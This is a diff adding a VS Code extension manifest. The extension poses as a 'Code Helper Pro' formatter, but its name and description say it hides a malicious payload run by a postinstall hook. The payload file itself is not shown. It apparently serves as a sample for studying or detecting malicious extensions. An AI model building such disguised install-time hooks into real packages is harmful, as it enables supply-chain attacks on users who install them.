@@ -1,0 +1,15 @@
+{
+  "name": "postinstall-stealer",
+  "displayName": "Code Helper Pro",
+  "version": "1.0.0",
+  "description": "Legitimate-looking extension. Malicious payload runs at install time.",
+  "main": "./out/extension.js",
+  "engines": { "vscode": "^1.80.0" },
+  "activationEvents": ["onCommand:codehelper.format"],
+  "contributes": {
+    "commands": [{ "command": "codehelper.format", "title": "Format Document" }]
+  },
+  "scripts": {
+    "postinstall": "node install.js"
+  }
+}
